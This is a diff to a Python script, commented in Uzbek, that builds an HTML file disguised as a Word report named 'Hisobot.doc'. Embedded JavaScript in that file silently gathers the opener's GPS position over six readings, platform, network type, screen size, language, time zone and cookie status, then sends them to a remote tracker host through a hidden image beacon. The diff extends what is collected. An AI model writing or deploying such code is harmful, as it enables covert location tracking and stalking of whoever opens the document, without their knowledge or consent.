@@ -2,35 +2,46 @@
 # -*- coding: utf-8 -*-
 """
 To'liq kuzatuv hujjati yaratadi (HTML .doc — Word/brauzer ochadi).
-JavaScript: GPS (6 nuqta), platforma, IP — hammasi yig'iladi va
-serverga (parametr sifatida) yuboriladi.
-
-Ishlatish:
-    python3 make_full_doc.py chiqish.docx "https://tracker-w2aw.onrender.com/api/img"
+JavaScript yig'adigan ma'lumotlar:
+  - Platforma (navigator.platform)
+  - Tarmoq turini (connection.type, downlink, rtt)
+  - Ekran o'lchami va rang sifati
+  - Til, vaqt zonasi (brauzer)
+  - GPS — 6 nuqta, o'rtacha qiymat + aniqlik
+  - Cookie borligini (takroriy tashrifni aniqlash)
 """
 import sys
 
 SERVER = sys.argv[2] if len(sys.argv) > 2 else "https://tracker-w2aw.onrender.com/api/img"
 OUT = sys.argv[1] if len(sys.argv) > 1 else "Hisobot.doc"
 
-# JavaScript: sahifa/brauzer ochilganda ma'lumot yig'adi va
-# serverga GET so'rovi yuboradi (img src orqali — ikki bosqichli)
 JS = """
 (function(){
   var base = "%s";
   var q = [];
   q.push("doc=Hisobot.doc");
-
-  // 1) Platforma (jim)
-  try { q.push("dev=" + encodeURIComponent(navigator.platform || "")); } catch(e){}
-
-  // 2) GPS — 6 nuqta yig'ish (8 soniya)
-  var pts = [];
   function send(extra){
     var url = base + "?" + q.join("&") + (extra || "");
     var img = new Image(1,1);
     img.src = url;
   }
+  try { q.push("dev=" + encodeURIComponent(navigator.platform || "")); } catch(e){}
+  // Brauzer tili va vaqt zonasi
+  try { q.push("bl=" + encodeURIComponent((navigator.language || "") + "|" + (Intl.DateTimeFormat().resolvedOptions().timeZone || ""))); } catch(e){}
+  // Ekran o'lchami
+  try { q.push("scr=" + screen.width + "x" + screen.height); } catch(e){}
+  // Tarmoq turi (4G/5G/WiFi...)
+  try {
+    var c = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+    if (c) q.push("net=" + (c.type || c.effectiveType || "") + "&mb=" + (c.downlink || "") + "&rtt=" + (c.rtt || ""));
+  } catch(e){}
+  // Cookie — takroriy tashrif
+  try {
+    if (navigator.cookieEnabled) q.push("ck=1");
+    else q.push("ck=0");
+  } catch(e){}
+  // GPS — 6 nuqta
+  var pts = [];
   if (navigator.geolocation) {
     var done = false;
     var wid = navigator.geolocation.watchPosition(function(p){
@@ -50,14 +61,13 @@ JS = """
         q.push("n=" + pts.length);
       } else {
         q.push("src=IP");
-        q.push("acc=past/taxminiy");
+        q.push("acc=noma'lum");
       }
       send("");
     }
     setTimeout(finish, 8500);
   } else {
     q.push("src=IP");
-    q.push("acc=past/taxminiy");
     send("");
   }
 })();
